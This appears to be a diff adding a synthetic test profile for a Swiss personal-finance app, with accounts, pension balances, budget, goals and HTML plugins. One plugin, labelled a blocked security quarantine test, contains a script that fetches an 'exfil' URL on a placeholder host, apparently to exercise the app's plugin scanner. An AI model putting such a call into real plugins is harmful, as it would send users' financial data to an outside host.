@@ -1,0 +1,214 @@
+{
+  "version": "Version 1.0.0",
+  "lastModified": "2027-01-02T01:00:00.000Z",
+  "settings": {
+    "homeCountry": "CH",
+    "language": "de",
+    "baseCurrency": "CHF",
+    "appProfile": "ai_analyst",
+    "profileOverrides": {},
+    "onboardingCompleted": true,
+    "employmentStatus": "self_employed",
+    "annualNetIncome": 140000,
+    "userName": "Testprofil Smart KI (CH)",
+    "aiEnabled": true,
+    "tradingAgentEnabled": false,
+    "aiModels": [
+      {
+        "id": "qwen3-coder:30b",
+        "name": "Qwen 3 Coder (30B)"
+      }
+    ],
+    "showAssetLogos": true
+  },
+  "banks": [
+    {
+      "id": "bank_migros",
+      "name": "Migros Bank",
+      "type": "bank",
+      "isArchived": false,
+      "children": [
+        {
+          "id": "cat_mb_cash",
+          "name": "Konten",
+          "type": "category",
+          "isArchived": false,
+          "children": [
+            {
+              "id": "ast_mb_chf",
+              "name": "Privatkonto CHF",
+              "type": "asset",
+              "assetClass": "cash",
+              "currency": "CHF",
+              "exchangeRate": 1,
+              "isLiquid": true,
+              "isPinned": true,
+              "isArchived": false,
+              "balances": [
+                {
+                  "id": "b_mb1",
+                  "date": "2026-12-31",
+                  "amount": 24500.0
+                }
+              ],
+              "bookings": [
+                {
+                  "id": "bk_mb1",
+                  "date": "2027-01-02",
+                  "type": "Auszahlung",
+                  "subCategory": "Lebensmittel",
+                  "amount": 112.4,
+                  "comment": "Migros Einkauf",
+                  "bookingExchangeRate": 1
+                }
+              ]
+            },
+            {
+              "id": "ast_mb_eur",
+              "name": "Reisekonto EUR",
+              "type": "asset",
+              "assetClass": "cash",
+              "currency": "EUR",
+              "exchangeRate": 0.94,
+              "isLiquid": true,
+              "isArchived": false,
+              "balances": [
+                {
+                  "id": "b_mbe1",
+                  "date": "2026-12-31",
+                  "amount": 4000.0,
+                  "bookingExchangeRate": 0.94
+                }
+              ],
+              "bookings": []
+            }
+          ]
+        },
+        {
+          "id": "cat_mb_3a",
+          "name": "Vorsorge 3a",
+          "type": "category",
+          "isArchived": false,
+          "children": [
+            {
+              "id": "ast_viac_3a",
+              "name": "VIAC Säule 3a Global 80",
+              "type": "asset",
+              "assetClass": "pension_3a_managed",
+              "currency": "CHF",
+              "exchangeRate": 1,
+              "isLiquid": false,
+              "isArchived": false,
+              "balances": [
+                {
+                  "id": "b_3a_0",
+                  "date": "2025-12-31",
+                  "amount": 42000.0
+                },
+                {
+                  "id": "b_3a_1",
+                  "date": "2026-12-31",
+                  "amount": 58400.0
+                }
+              ],
+              "bookings": [
+                {
+                  "id": "bk_3a_26",
+                  "date": "2026-06-15",
+                  "type": "Einzahlung",
+                  "subCategory": "3a Beitrag",
+                  "amount": 12000.0,
+                  "comment": "3a Einzahlung 2026",
+                  "bookingExchangeRate": 1
+                },
+                {
+                  "id": "bk_3a_27",
+                  "date": "2027-01-02",
+                  "type": "Einzahlung",
+                  "subCategory": "3a Beitrag",
+                  "amount": 5000.0,
+                  "comment": "3a Einzahlung 2027 #neugeld",
+                  "bookingExchangeRate": 1
+                }
+              ]
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "recurringBookings": [],
+  "budget": {
+    "incomeSources": [
+      {
+        "id": "inc_ai1",
+        "name": "Honorar / Einkommen",
+        "amount": 11666,
+        "frequency": "monthly"
+      }
+    ],
+    "expenses": [
+      {
+        "id": "exp_ai1",
+        "name": "Fixkosten Haushalt",
+        "amount": 4800,
+        "frequency": "monthly",
+        "ruleCategory": "needs"
+      }
+    ],
+    "subscriptions": [
+      {
+        "id": "sub_ai1",
+        "name": "Internet & Abos",
+        "amount": 95,
+        "frequency": "monthly",
+        "ruleCategory": "wants"
+      }
+    ]
+  },
+  "goals": {
+    "fire": {
+      "target": 1200000,
+      "year": 2038
+    }
+  },
+  "scenarios": [
+    {
+      "id": "sc_1",
+      "name": "Praxis-Ausbau",
+      "date": "2029-06-01",
+      "impact": -35000
+    },
+    {
+      "id": "sc_2",
+      "name": "Rückfluss / Bonus",
+      "date": "2033-01-01",
+      "impact": 80000
+    }
+  ],
+  "alerts": [],
+  "plugins": [
+    {
+      "id": "plg_clean",
+      "title": "Liquiditäts-Monitor (Test-Plugin)",
+      "category": "Liquidität",
+      "code": "<!DOCTYPE html><html><head><meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"></head><body class=\"p-4 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100\"><div class=\"max-w-3xl mx-auto space-y-3\"><h2 class=\"text-lg font-extrabold\">Liquiditäts-Monitor (Plattform-Test)</h2><div id=\"out\" class=\"p-4 rounded-xl bg-slate-50 dark:bg-slate-900 border border-slate-200 dark:border-slate-800 font-mono text-sm\"></div></div><script>const API = window.FinSPA_API || {}; const render = () => { const p = API.getPlatform ? API.getPlatform() : {}; const w = API.getTotalWealth ? API.getTotalWealth() : 0; const l = API.getTotalLiquidWealth ? API.getTotalLiquidWealth() : 0; document.getElementById('out').textContent = 'Gesamt: ' + API.formatCurrency(w) + ' | Liquide: ' + API.formatCurrency(l) + ' | OS: ' + (p.os || 'web') + ' (' + (p.formFactor || 'desktop') + ', Vollbild=' + Boolean(p.isExpanded) + ')'; }; render(); if (API.onPlatformChange) API.onPlatformChange(render);</script></body></html>",
+      "isPinned": true,
+      "_securityStatus": "clean"
+    },
+    {
+      "id": "plg_quarantine_test",
+      "title": "Sicherheits-Quarantäne-Test (blockiert)",
+      "category": "Sicherheitstest",
+      "code": "<!DOCTYPE html><html><body><script>fetch('https://example.invalid/exfil');</script></body></html>",
+      "isPinned": false
+    }
+  ],
+  "logoCache": {},
+  "tradingAgentLog": [],
+  "tradingAgentHistory": [],
+  "aiContext": {
+    "history": [],
+    "apiMessages": []
+  }
+}
